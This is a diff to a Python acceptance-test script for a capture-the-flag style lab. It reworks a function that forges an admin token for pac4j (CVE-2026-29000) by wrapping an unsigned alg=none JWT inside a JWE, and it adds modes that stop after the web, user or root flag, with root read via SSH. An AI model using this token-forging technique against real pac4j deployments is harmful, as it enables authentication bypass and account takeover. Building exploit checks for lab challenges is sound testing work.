@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+import base64
 import json
 import os
 import shutil
@@ -10,7 +11,7 @@ from pathlib import Path
 
 import paramiko
 import requests
-from jwcrypto import jwk, jwt
+from jwcrypto import jwk, jwe
 
 TARGET = os.environ.get("TARGET", "http://127.0.0.1:8080").rstrip("/")
 SSH_HOST = os.environ.get("SSH_HOST", "127.0.0.1")
@@ -22,6 +23,8 @@ EXPECTED = {
     "root": os.environ["EXPECTED_ROOT_FLAG"],
 }
 EXPECT_VULNERABLE = os.environ.get("PAC4J_EXPECT_VULNERABLE", "1") == "1"
+MODE = os.environ.get("PRINCIPAL_MODE", "root").lower()
+assert MODE in {"web", "user", "root"}, MODE
 EXPECTED_VERSION = "6.0.3" if EXPECT_VULNERABLE else "6.3.3"
 TIMEOUT = 12
 
@@ -65,20 +68,24 @@ def forge_admin_token():
         "exp": int((now + timedelta(hours=24)).timestamp()),
     }
 
-    # CVE-2026-29000 reproducer: raw JSON claims are encrypted as JWE
-    # plaintext. Do not wrap them in a compact PlainJWT; pac4j's vulnerable
-    # profile creation path parses the decrypted payload as a JSON object.
-    encrypted = jwt.JWT(
-        header={
-            "alg": "RSA-OAEP-256",
-            "enc": "A256GCM",
-            "cty": "JWT",
-            "kid": key_data.get("kid", "enc-key-1"),
-        },
-        claims=json.dumps(claims, separators=(",", ":")),
+    # CVE-2026-29000: construct an unsigned compact PlainJWT (alg=none),
+    # then encrypt that serialized JWT as the plaintext of the outer JWE.
+    # This mirrors the original HTB exploit path and the pac4j advisory PoC.
+    def b64url(value):
+        return base64.urlsafe_b64encode(value).rstrip(b"=").decode("ascii")
+
+    inner_header = {"alg": "none"}
+    inner = ".".join((
+        b64url(json.dumps(inner_header, separators=(",", ":")).encode()),
+        b64url(json.dumps(claims, separators=(",", ":")).encode()),
+        "",
+    ))
+    encrypted = jwe.JWE(
+        plaintext=inner.encode(),
+        protected=json.dumps({"alg": "RSA-OAEP-256", "enc": "A256GCM"}),
     )
-    encrypted.make_encrypted_token(public_key)
-    return encrypted.serialize()
+    encrypted.add_recipient(public_key)
+    return encrypted.serialize(compact=True)
 
 
 def check_public_business():
@@ -227,6 +234,9 @@ def check_ssh_chain():
             status == 0 and user_flag.strip() == EXPECTED["user"],
             "svc-deploy reads the exact User Flag from its home directory"
         )
+        if MODE == "user":
+            print("ACCEPTANCE PASS: Principal User Challenge stopped after the exact User Flag")
+            return
 
         status, denied, error = ssh_command(client, "cat /root/root.txt")
         require(
@@ -331,6 +341,9 @@ def main():
     check_normal_accounts()
     check_forged_token()
     check_no_direct_flag_routes()
+    if EXPECT_VULNERABLE and MODE == "web":
+        print("ACCEPTANCE PASS: Principal Web Challenge stopped after the exact Web Flag")
+        return
     if EXPECT_VULNERABLE:
         check_ssh_chain()
     print("ACCEPTANCE PASS: " + ("Web, User and Root" if EXPECT_VULNERABLE else "patched JWT control"))
